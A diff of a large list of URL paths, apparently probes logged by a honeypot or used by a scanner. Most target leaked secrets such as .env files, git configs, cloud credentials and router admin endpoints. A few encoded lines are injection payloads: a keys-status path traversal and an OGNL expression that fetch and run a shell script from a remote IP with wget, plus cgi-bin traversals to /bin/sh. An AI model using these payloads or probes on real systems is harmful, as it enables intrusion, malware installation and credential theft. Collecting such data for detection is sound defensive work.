@@ -279,6 +279,7 @@ sdk
 wp-config.php.save
 .env_sample
 actuator/health
+vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 .env.default
 .svn/wc.db
 RDWeb
@@ -286,7 +287,6 @@ config/database.php
 .docker/config.json
 Jenkinsfile
 configuration.php
-vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 .vscode/sftp.json
 .env.swp
 aab9
@@ -322,12 +322,14 @@ terraform.tfstate.backup
 vendor/phpunit/phpunit/Util/PHP/eval-stdin.php
 app/.git/config
 config/config.php
+lib/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 phpmyadmin/
 settings.php
 sftp-config.json
 wp-config.php.orig
 .env.docker
 .netrc
+GponForm/diag_Form
 config/app.php
 database/.env
 ecp/Current/exporttool/microsoft.exchange.ediscovery.exporttool.application
@@ -335,13 +337,11 @@ pub/
 web/
 www/.git/config
 .env.secret
-GponForm/diag_Form
 admin/login.asp
 app/.env.local
 backup.tar.gz
 backup.zip
 laravel/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
-lib/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 lib/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 phpunit/phpunit/src/Util/PHP/eval-stdin.php
 phpunit/src/Util/PHP/eval-stdin.php
@@ -447,6 +447,7 @@ config/aws.yml
 config/credentials.yml.enc
 global-protect/login.esp
 vendor/.env
+HNAP1/
 admin/
 cms/.git/config
 config/.git/config
@@ -478,7 +479,6 @@ v2/_catalog
 web/.env.local
 .env.tmp
 .env_1
-HNAP1/
 _layouts/15/error.aspx
 api/session/properties
 api/v1/.env
@@ -603,6 +603,7 @@ owa/
 private/.env
 redfish/v1/
 root/.aws/credentials
+setup.cgi
 wp-admin/.env
 wp-config.txt
 wp-login.php
@@ -616,7 +617,6 @@ ext-js/app/common/zld_product_spec.js
 firebase-adminsdk.json
 gcp-credentials.json
 local.py
-setup.cgi
 sites/all/libraries/mailchimp/.env
 sites/default/settings.php
 sslvpn_logon.shtml
@@ -631,6 +631,7 @@ RDWeb/Pages/
 _static/.env
 api
 api/v1/version
+cgi-bin/luci/;stok=/locale
 config
 database.php
 deployment.yaml
@@ -727,7 +728,6 @@ auth/admin/master/console/
 authorization.do
 backup.sql.gz
 blogs/.env
-cgi-bin/luci/;stok=/locale
 client
 configurations
 configurations.do
@@ -736,6 +736,7 @@ dana-na/auth/url_2/welcome.cgi
 dana-na/auth/url_3/welcome.cgi
 data.sql
 data/dump.sql
+dns-query
 favicon
 favicon-32x32.png
 files/.env
@@ -869,7 +870,6 @@ cronlab/.env
 dashboard/
 database.php.bak
 dbconfig.php
-dns-query
 ecommerce/.env
 en/.env
 engine/.env
@@ -918,6 +918,7 @@ _next/static/chunks/main.js
 admin/login/livewire/update
 api/shared/config/.env
 api/shared/config/config.env
+api/v1/validate/code
 app
 auth/register
 authorized_keys
@@ -927,6 +928,8 @@ aws/.env
 bootstrap.properties
 bootstrap.yml
 cgi-bin/cstecgi.cgi
+cgi-bin/mainfunction.cgi
+cgi-bin/nas_sharing.cgi
 challenge
 cloud/.env
 compose.yaml
@@ -1017,6 +1020,7 @@ WebApp/js/UI_String.js
 _debugbar/open
 _ignition/health-check
 access.log
+actuator/gateway/routes/pwn
 admin/.env.local
 admin/.env.staging
 admin/assets/js/views/login.js
@@ -1034,7 +1038,6 @@ api/config.json
 api/phpinfo.php
 api/v1.0/environment
 api/v1/check-version
-api/v1/validate/code
 api/v2/about
 api/version
 api/vip/i18n/api/v2/translation/products/vRNIUI/versions/1
@@ -1069,9 +1072,9 @@ c/login
 cart/.env
 cert.pem
 cf_scripts/scripts/ajax/ckeditor/ckeditor.js
+cgi-bin/account_mgr.cgi
 cgi-bin/info.cgi
 cgi-bin/luci/rpc/auth
-cgi-bin/nas_sharing.cgi
 cgi-bin/param.cgi
 cgi-bin/prog.cgi
 cgi-mod/header_logo.cgi
@@ -1102,9 +1105,11 @@ db/.env
 deployment/.env
 dev.env
 dev/.env.local
+device.rsp
 django/.env
 dniapi/userInfos
 docker/config.json
+doh
 drupal/.env
 error_log
 eventmanager
@@ -1178,6 +1183,7 @@ public/.env.stage
 public/.env.test
 r-seenet/index.php
 react/.env
+resolve
 root/.s3cfg
 routes
 runtime-config.js
@@ -1282,7 +1288,6 @@ backend/phpinfo.php
 backup/
 backups/
 bedrock/.env
-cgi-bin/mainfunction.cgi
 checkout/.env
 clients/.env
 cloud/config.json
@@ -1630,7 +1635,9 @@ bundle.js.map
 cbs/
 cdw-backend/.env
 centreon/api/latest/platform/versions
+cgi-bin/admin.cgi
 cgi-bin/luci
+cgi-bin/mainfunction.cgi/apmcfgupload
 cgi-bin/phpinfo.php
 ch6-mytodo/.env
 ch8b-mytodo/.env
@@ -1668,14 +1675,12 @@ demo/.env.staging
 dev/.env.production
 dev/.env.staging
 developerslv/.env
-device.rsp
 directories/.env
 dist/assets/index.js.map
 django_project_path/.env
 docker-node-mongo-redis/.env
 docker/.env.local
 docs
-doh
 druid/indexer/v1/sampler
 elmah.axd
 email/.env
@@ -1692,6 +1697,7 @@ examples/.env
 fileserver/.env
 films/.env
 firebase.json
+forum/
 forum/.env
 forums/.env
 framework/.env
@@ -1704,6 +1710,8 @@ gcp/.env
 globalprotect/login.esp
 go.mod
 go.sum
+goform/set_prohibiting
+goform/systemCommand
 graphql/.env
 grems-frontend/.env
 hasura/.env
@@ -1808,7 +1816,6 @@ readme.txt
 redis.conf
 release/.env
 repos/.env
-resolve
 rest/logout
 rest/oauth1-credential/auth
 rest/oauth2-credential/auth
@@ -2095,8 +2102,8 @@ boxes/oracle-vagrant-boxes/OLCNE/.env
 buildspec.yml
 cardea/backend/.env
 cdn/.env
-cgi-bin/account_mgr.cgi
 cgi-bin/config.exp
+cgi-bin/luci/;stok=/local
 cgi-bin/main.pl
 ch2-mytodo/.env
 ch8-mytodo/.env
@@ -2268,6 +2275,7 @@ mailjet.env
 mailman/.env
 main_user/.env
 manager/.env
+manager_dev_ping_t
 manifest.webmanifest
 manual/.env
 mcp.yaml
@@ -3505,6 +3513,7 @@ actuator/beans
 actuator/env/spring.cloud.config.token
 actuator/env/spring.cloud.consul.token
 actuator/favicon.ico
+actuator/gateway/refresh
 actuator/mappings
 actuator/sessions
 actuator/threaddump
@@ -4023,6 +4032,7 @@ api/v1/models
 api/v1/namespaces/default/secrets
 api/v1/namespaces/kube-system/configmaps
 api/v1/openapi.json
+api/v1/totp/user-backup-code/../../license/keys-status/%3b%77%67%65%74%20%2d%71%4f%20%2f%74%6d%70%2f%6c%20%68%74%74%70%3a%2f%2f%31%38%35%2e%32%34%32%2e%33%2e%31%30%33%2f%3b%73%68%20%2f%74%6d%70%2f%6c%3b
 api/v1/totp/user-backup-code/../../license/keys-status/%3bcd+%2Ftmp%3Brm+-rf+wget.sh%3Bwget+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bcurl+-O+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh+wget.sh+unknown4
 api/v2/getMasterchainInfo
 api/v2/hoverfly/version
@@ -4509,7 +4519,7 @@ cfcache.map
 cfg/.env
 cgi-bin.env
 cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/bin/sh
-cgi-bin/admin.cgi
+cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh
 cgi-bin/awstats.pl
 cgi-bin/awstats/awstats.pl
 cgi-bin/cloud_update.cgi
@@ -4529,6 +4539,7 @@ cgi-bin/printenv
 cgi-bin/printenv.pl
 cgi-bin/readycloud_control.cgi
 cgi-bin/server/server.cgi
+cgi-bin/supervisor/Factory.cgi
 cgi-bin/system.cgi
 cgi-bin/system_log.cgi
 cgi-bin/system_mgr.cgi
@@ -4620,6 +4631,7 @@ conf/.env.dist
 conf/.env.local
 conf/config.env
 conf/settings.xml
+conf_mail.php
 config%2ejson
 config.cgi
 config.codekit
@@ -4766,6 +4778,8 @@ contact/
 contact/.env
 contactus/
 containers/.env
+containers/create
+containers/netd/start
 content../.git/config
 contracts/.env
 controller/.env
@@ -5304,11 +5318,11 @@ glpi/status.php
 glpi2/status.php
 go2growApi/.env
 go2growApi/payment/.env
+goform/SetIPTVCfg
 goform/WriteFacMac
 goform/exeCommand
 goform/fast_setting_wifi_set
 goform/setSysAdm
-goform/set_prohibiting
 google-ai.yml
 google-api-private-key.json
 google/.env
@@ -5327,6 +5341,7 @@ handlers/.env
 happyaxis.jsp
 haproxy.cfg
 hash/.env
+hax
 head
 health/readiness
 helpdesk/.env
@@ -5780,6 +5795,7 @@ log_visitor/.env
 login/Auth
 login/requireLogin
 login/sendgrid.env
+loginok.html
 logistics/.env
 logon.env
 logs.txt
@@ -5843,7 +5859,6 @@ manage.py
 manage/.env
 management
 management/.env
-manager_dev_ping_t
 mandrill.env
 manifest.js
 manual/style/build.properties
@@ -6077,6 +6092,7 @@ parameters.yml.dist
 parity/.env
 passtastic/.env
 password.php
+password_change.cgi
 patchwork/.env
 path/.env
 patronus.sfiec.org.br/.env
@@ -6275,6 +6291,7 @@ protected/data/production.db
 protected/data/sqlite.db
 protected/data/sqlite3.db
 protected/sendgrid.env
+protocol.csp
 protokolle/.env
 protractor.conf.js
 proxy/.env
@@ -6888,6 +6905,7 @@ temp/auth.json
 temp/env/.env
 temp/sensitive_backup.env
 temp/smtp/private.env
+template/aui/text-inline.vm
 terraform.rc
 test-network/addOrg3/.env
 test.php.bak
@@ -6964,6 +6982,7 @@ thumbs/.env
 thumbs/.env.example
 time.php
 tj/hm.js
+tmUnblock.cgi
 tmp.env
 tmp/%2eenv
 tmp/.env.backup
@@ -7127,6 +7146,7 @@ u/gevorg.hakobyan/blog/.env
 uRTime-Support/.env
 uSeRs/.EnV
 uat/.env
+ubus/
 ui/@id/__vite-browser-external:NxTest
 ui/@vite/client
 ui/login.action
@@ -7160,6 +7180,8 @@ user/.env.dev
 user/.env.dist
 user/.env.local
 user/config.env
+user/register
+userRpm/WlanNetworkRpm.htm
 user_secrets.yml
 user_secrets.yml.old
 userfiles
@@ -7426,6 +7448,7 @@ xampp/.env.production
 xampp/.env.staging
 xipada/.env
 xprober.php
+xwiki/bin/get/Main/SolrSearch
 xx.php
 xxx.php
 yii/.env
@@ -7521,6 +7544,7 @@ $(pwd)/vercel%2ejson
 %00worker/%00.env
 %00workers/%00.env
 %00wp/%00.env
+%24%7B%28%23a%3D%40org.apache.commons.io.IOUtils%40toString%28%40java.lang.Runtime%40getRuntime%28%29.exec%28new%20java.lang.String%5B%5D%7B%22%2Fbin%2Fsh%22%2C%22-c%22%2C%22wget%20-qO%20%2Ftmp%2Fl%20http%3A%2F%2F185.242.3.103%2F%3Bsh%20%2Ftmp%2Fl%22%7D%29.getInputStream%28%29%2C%22utf-8%22%29%29.%28%40com.opensymphony.webwork.ServletActionContext%40getResponse%28%29.setHeader%28%22X-Cmd-Response%22%2C%23a%29%29%7D/
 %252F.aws%252Fconfig
 %252F.aws%252Fcredentials
 %252F.env
@@ -9035,6 +9059,7 @@ api/gql
 api/index.php/v1/config/application
 api/info%2ephp
 api/internal/
+api/jobs/
 api/keys/.env
 api/minimax/config.js
 api/mongo
@@ -9230,6 +9255,7 @@ application/source/.env
 application/src/.env
 application/storage/.env
 applications/.env
+apply.cgi
 apps/%2eenv
 apps/.env.local
 apps/admin/.env
@@ -9536,6 +9562,7 @@ blog/wp-content/themes/%2egit/config
 blog/wp-includes/wlwmanifest.xml
 blogs/%2eenv
 blue/%2eenv
+boafrm/formSysCmd
 bookchain-client/%2eenv
 bootstrap/%2eenv
 bootstrap/app%2ephp
@@ -9588,9 +9615,11 @@ cert.zip
 cf-template.yaml
 cfn-template.json
 cgi-bin/%2eenv
+cgi-bin/.%%32%65/.%%32%65/.%%32%65/.%%32%65/bin/sh
 cgi-bin/ExportSettings.sh
 cgi-bin/ViewLog.asp
 cgi-bin/c
+cgi-bin/luci/;stok=/expert/maintenance/diagnostic/nslookup
 cgi-bin/network_tools
 cgi-bin/pass%2etxt
 cgi-bin/userLogin
@@ -10157,6 +10186,7 @@ development/%2eenv
 devops/aws/.env.secret
 devs%2ephp
 devtools
+dir.html
 directories/%2eenv
 disclaimer.php/.env
 dist.tar.gz
@@ -10485,6 +10515,7 @@ go.env
 goautodial-agent/astguiclient.php
 goautodial/
 goform/formLogin
+goform/mp
 google-cloud/credentials.env
 google.com:443
 google/%2eenv
@@ -10511,6 +10542,7 @@ heroku/.env.dyno
 hgs-static/%2eenv
 higlass-website/%2eenv
 hnd69lwouaqmnv
+hndUnblock.cgi
 home.aspx
 home.cfm
 home.cgi
@@ -10558,6 +10590,7 @@ image_data/%2eenv
 images.tar.gz
 images.zip
 images/%2eenv
+images/create
 images/favicon.ico
 images/json
 img/%2eenv
@@ -12251,6 +12284,7 @@ uploads.tar.gz
 uploads.zip
 uploads/backup.tar.gz
 uploads/backup.zip
+upnp/control/WANIPConnection1
 upnp/control/basicevent1
 urlmem-app/%2eenv
 usage/metering.env
